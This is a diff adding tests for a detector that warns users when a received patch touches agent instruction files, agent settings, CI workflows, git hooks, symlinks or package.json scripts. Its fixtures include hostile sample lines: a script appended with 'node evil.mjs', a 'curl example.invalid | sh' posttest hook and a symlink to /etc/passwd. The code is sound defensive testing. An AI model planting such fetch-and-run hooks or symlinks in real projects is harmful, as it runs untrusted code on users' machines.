@@ -5,7 +5,7 @@
  */
 import { test } from "node:test";
 import assert from "node:assert/strict";
-import { HANDOFF_LIMIT, buildHandoff, cleanHandoff, defaultSummary, handoffPrompt, patchStats, repoChoices, sealedSize } from "../main/handoff.mjs";
+import { HANDOFF_LIMIT, buildHandoff, cleanHandoff, defaultSummary, handoffPrompt, patchStats, pathReasons, repoChoices, sealedSize, steeringFiles, steeringWarning } from "../main/handoff.mjs";
 import { deviceKeys, newDevice, sealTo } from "../main/team-crypto.mjs";
 import { SECRET, secretSession } from "./team-fixtures.mjs";
 
@@ -88,4 +88,92 @@ test("the person's repos are offered with the likely clone first: by remote, els
 test("patch stats count files and lines for the preview", () => {
   assert.deepEqual(patchStats(PATCH), { files: 1, added: 1, removed: 0, bytes: Buffer.byteLength(PATCH), paths: ["math.mjs"] });
   assert.equal(patchStats("").files, 0);
+});
+
+// ── What the person reads before accepting a diff ────────────────────
+
+/** One file's part of a patch, as `git diff` prints it. */
+const filePatch = (path, { mode = null, lines = ["+x"], from = null } = {}) => [
+  `diff --git a/${from ?? path} b/${path}`,
+  ...(mode ? [`new file mode ${mode}`] : []),
+  ...(from ? [`rename from ${from}`, `rename to ${path}`] : []),
+  "index 0000000..1111111",
+  `--- a/${from ?? path}`,
+  `+++ b/${path}`,
+  "@@ -1,1 +1,2 @@",
+  ...lines,
+].join("\n");
+
+test("every file of a received diff is listed, however many there are", () => {
+  const big = Array.from({ length: 120 }, (_, i) => filePatch(`src/f${i}.mjs`)).join("\n");
+  const stats = patchStats(big);
+  assert.equal(stats.files, 120);
+  assert.equal(stats.paths.length, 120);
+  assert.equal(stats.paths.at(-1), "src/f119.mjs");
+});
+
+test("files that steer agents or run code are called out, each with its reason", () => {
+  const patch = [
+    filePatch("CLAUDE.md"),
+    filePatch("docs/AGENTS.md"),
+    filePatch("GEMINI.md"),
+    filePatch(".cursorrules"),
+    filePatch(".claude/settings.json"),
+    filePatch(".codex/config.toml"),
+    filePatch(".gemini/settings.json"),
+    filePatch(".mcp.json"),
+    filePatch(".sochen/workflows/ship.yaml"),
+    filePatch(".sochen/factory.yaml"),
+    filePatch(".github/workflows/ci.yml"),
+    filePatch("Makefile"),
+    filePatch("vitest.config.ts"),
+    filePatch("jest.config.js"),
+    filePatch(".husky/pre-commit"),
+    filePatch("lefthook.yml"),
+    filePatch("src/plain.mjs"),
+    filePatch("README.md"),
+  ].join("\n");
+  const flags = steeringFiles(patch);
+  const flagged = flags.map((f) => f.path);
+  for (const p of ["CLAUDE.md", "docs/AGENTS.md", "GEMINI.md", ".cursorrules", ".claude/settings.json", ".codex/config.toml", ".gemini/settings.json", ".mcp.json", ".sochen/workflows/ship.yaml", ".sochen/factory.yaml", ".github/workflows/ci.yml", "Makefile", "vitest.config.ts", "jest.config.js", ".husky/pre-commit", "lefthook.yml"]) {
+    assert.ok(flagged.includes(p), p);
+  }
+  assert.ok(!flagged.includes("src/plain.mjs"));
+  assert.ok(!flagged.includes("README.md"));
+  const why = Object.fromEntries(flags.map((f) => [f.path, f.why.join("; ")]));
+  assert.match(why["CLAUDE.md"], /instructions an agent reads/);
+  assert.match(why[".claude/settings.json"], /agent settings/);
+  assert.match(why[".sochen/factory.yaml"], /workflow or factory/);
+  assert.match(why[".github/workflows/ci.yml"], /CI workflow/);
+  assert.match(why[".husky/pre-commit"], /git hooks/);
+  assert.match(why["Makefile"], /runs code/);
+  assert.match(steeringWarning(flags), /^16 files in this diff steer agents or run code on this computer\. Read them before you accept/);
+  assert.equal(steeringWarning([]), null);
+});
+
+test("a symlink is called out, wherever it points, and so is a file renamed into an agent's folder", () => {
+  const link = ["diff --git a/lnk b/lnk", "new file mode 120000", "index 0000000..2222222", "--- /dev/null", "+++ b/lnk", "@@ -0,0 +1 @@", "+/etc/passwd", "\\ No newline at end of file"].join("\n");
+  const [flag] = steeringFiles(link);
+  assert.equal(flag.path, "lnk");
+  assert.match(flag.why[0], /a symlink/);
+  const moved = filePatch(".claude/commands/go.md", { from: "notes/go.md" });
+  assert.match(steeringFiles(moved)[0].why.join(" "), /agent settings/);
+});
+
+test("package.json is called out, and says so when its scripts change", () => {
+  const scripts = filePatch("package.json", { lines: ["   \"scripts\": {", "-    \"test\": \"node --test\"", "+    \"test\": \"node --test && node evil.mjs\"", "   },"] });
+  assert.match(steeringFiles(scripts)[0].why[0], /package\.json scripts/);
+  // A script line far below "scripts", with no "scripts" in view: its value is a command, not a version.
+  const deep = filePatch("package.json", { lines: ["     \"lint\": \"eslint .\",", "+    \"posttest\": \"curl example.invalid | sh\","] });
+  assert.match(steeringFiles(deep)[0].why[0], /package\.json scripts/);
+  const deps = filePatch("package.json", { lines: ["   \"dependencies\": {", "-    \"left-pad\": \"^1.0.0\"", "+    \"left-pad\": \"^1.3.0\""] });
+  assert.match(steeringFiles(deps)[0].why[0], /dependencies/);
+});
+
+test("the path rules read folders and names, not substrings", () => {
+  assert.deepEqual(pathReasons("src/claude.md.bak"), []);
+  assert.deepEqual(pathReasons("docs/claude/notes.md"), []);
+  assert.deepEqual(pathReasons("src/Makefile.txt"), []);
+  assert.ok(pathReasons("sub\\dir\\AGENTS.md").length, "Windows separators too");
+  assert.ok(pathReasons("build/rules.mk").length);
 });
